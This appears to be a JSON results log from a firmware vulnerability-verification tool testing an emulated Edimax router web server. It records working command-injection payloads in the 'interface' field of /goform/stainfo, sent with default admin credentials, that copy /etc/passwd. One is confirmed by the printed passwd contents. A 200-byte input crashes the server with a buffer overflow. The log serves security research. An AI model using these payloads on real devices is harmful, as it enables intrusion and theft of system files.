@@ -1,0 +1,346 @@
+{
+  "counts": {
+    "crash": 1,
+    "no-crash": 6,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 1
+  },
+  "verdicts": {
+    "dynamic_confirmed": 1,
+    "dynamic_crash": 1,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 2,
+  "positive": 2,
+  "control": {
+    "status": "no-crash",
+    "exit": 0,
+    "signal": "",
+    "elapsed": 0.7,
+    "resp": "HTTP/1.0 302 Redirect\r\nDate: Sun, 20 Dec 2026 07:38:20 GMT\r\nServer: Boa/0.94.14rc21\r\nAccept-Ranges: bytes\r\nConnection: close\r\nContent-Type: text/html\r\nLocation: /index1.asp\r\n\r\n<html><head></head><body>\r\n\t\tThis document has moved to a new <a href=\"http://(null)/index1.asp\">location</a>.\r\n\t\tPlease upd",
+    "resp_len": 367,
+    "runtime": "chroot+qemu-mipsel",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 2,
+      "function": "stainfo",
+      "address": "0x477314",
+      "endpoint": "stainfo",
+      "source": "websGetVar",
+      "source_param": "interface",
+      "sink": "system",
+      "sink_category": "ci",
+      "via": "v47",
+      "verdict": "dynamic_confirmed",
+      "rows": [
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "interface",
+            "value": "x'$(cp /etc/passwd /tmp/edimax_full_proof)'",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "71",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=x%27%24%28cp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%29%27",
+            "channel": "form",
+            "desc": "interface 塞 43 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 0.9,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=x'$(cp /etc/passwd /tmp/edimax_full_proof)'\" method=\"POST\" name=\"stainfo\">\n[&nbsp;&",
+            "resp_len": 4096,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "interface",
+            "value": "x'`cp /etc/passwd /tmp/edimax_full_proof`'",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "68",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=x%27%60cp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%60%27",
+            "channel": "form",
+            "desc": "interface 塞 42 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 1.6,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=x'`cp /etc/passwd /tmp/edimax_full_proof`'\" method=\"POST\" name=\"stainfo\">\n  </form>",
+            "resp_len": 390,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "interface",
+            "value": "x'\ncp /etc/passwd /tmp/edimax_full_proof\n'",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "68",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=x%27%0Acp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%0A%27",
+            "channel": "form",
+            "desc": "interface 塞 42 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 1.0,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=x'\ncp /etc/passwd /tmp/edimax_full_proof\n'\" method=\"POST\" name=\"stainfo\">\n  </form>",
+            "resp_len": 390,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "interface",
+            "value": "x'\ncp /etc/passwd /tmp/edimax_full_proof\n",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "65",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=x%27%0Acp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%0A",
+            "channel": "form",
+            "desc": "interface 塞 41 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 1.0,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=x'\ncp /etc/passwd /tmp/edimax_full_proof\n\" method=\"POST\" name=\"stainfo\">\n  </form>\n",
+            "resp_len": 389,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "interface",
+            "value": "cp /etc/passwd /tmp/edimax_full_proof",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "55",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=cp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof",
+            "channel": "form",
+            "desc": "interface 塞 37 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 0.8,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=cp /etc/passwd /tmp/edimax_full_proof\" method=\"POST\" name=\"stainfo\">\n  </form>\n\n</b",
+            "resp_len": 385,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "interface",
+            "value": ";cp /etc/passwd /tmp/edimax_full_proof;",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "61",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=%3Bcp+%2Fetc%2Fpasswd+%2Ftmp%2Fedimax_full_proof%3B",
+            "channel": "form",
+            "desc": "interface 塞 39 字节 命令注入"
+          },
+          "result": {
+            "status": "exec-confirmed",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 1.3,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=;cp /etc/passwd /tmp/edimax_full_proof;\" method=\"POST\" name=\"stainfo\">\n  </form>\n\n<",
+            "resp_len": 387,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": "",
+            "effect": "root:x:0:0:root:/root:/bin/sh\ndnrd:x:1:1:dnrd:/:/bin/sh\nbin:x:1:1:bin:/bin:\ndaemon:x:2:2:daemon:/sbin:\nadm:x:3:4:adm:/var/adm:\nlp:x:4:7:lp:/var/spool/lpd:\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/spool/mail:\nn"
+          }
+        }
+      ]
+    },
+    {
+      "chain_index": 1,
+      "function": "stainfo",
+      "address": "0x477314",
+      "endpoint": "stainfo",
+      "source": "websGetVar",
+      "source_param": "interface",
+      "sink": "sprintf",
+      "sink_category": "bof",
+      "via": "Var",
+      "verdict": "dynamic_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "sprintf",
+            "sink_category": "bof",
+            "param": "interface",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "74",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "interface 塞 64 字节 数据"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 1.0,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\" method=\"POST\" nam",
+            "resp_len": 412,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "stainfo",
+            "sink": "sprintf",
+            "sink_category": "bof",
+            "param": "interface",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/stainfo",
+            "method": "POST",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "210",
+              "Connection": "close",
+              "Authorization": "Basic YWRtaW46MTIzNA=="
+            },
+            "body": "interface=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "interface 塞 200 字节 数据"
+          },
+          "result": {
+            "status": "crash",
+            "exit": 0,
+            "signal": "SIGSEGV",
+            "elapsed": 0.2,
+            "resp": "<head>\n  <style>body { color: #333333; font: 9pt/18px \"Monospace\";font-weight:bold; }</style>\n<script type=\"text/javascript\" src=\"/file/javascript.js\"></script></head>\n<body>\n  <form action=\"/goform/stainfo?interface=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "resp_len": 548,
+            "runtime": "chroot+qemu-mipsel",
+            "stderr": "boa: server version Boa/0.94.14rc21\nboa: server built Apr  6 2022 at 16:11:50.\nboa: starting server pid=2002, port 80\nclient unexpectedly closed connection.\nclient unexpectedly closed connection.\nx$(cp /etc/passw  no private ioctls.\n\nclient unexpectedly closed connection.\nx`cp /etc/passwd  no private ioctls.\n\nclient unexpectedly closed connection.\nx\ncp /etc/passwd  no private ioctls.\n\nclient unexp"
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "mipsel",
+    "runtime": "chroot+qemu-mipsel",
+    "binary": "/home/vboxuser/cross-fw/edimax/rootfs/bin/webs",
+    "binary_sha256": "8dccd5230765576d34a3b79fcf2d5955e732892a78b3e016c4f4ca79c3a09958",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "cp /etc/passwd /tmp/edimax_full_proof",
+    "check": "/tmp/edimax_full_proof",
+    "one_shot": false,
+    "retry_on_error": true,
+    "rootfs": "/home/vboxuser/cross-fw/edimax/rootfs",
+    "host": "127.0.0.1",
+    "bootstrap_path": null
+  },
+  "generated_at": 1797752309.4849358,
+  "binary": "/home/vboxuser/cross-fw/edimax/rootfs/bin/webs"
+}
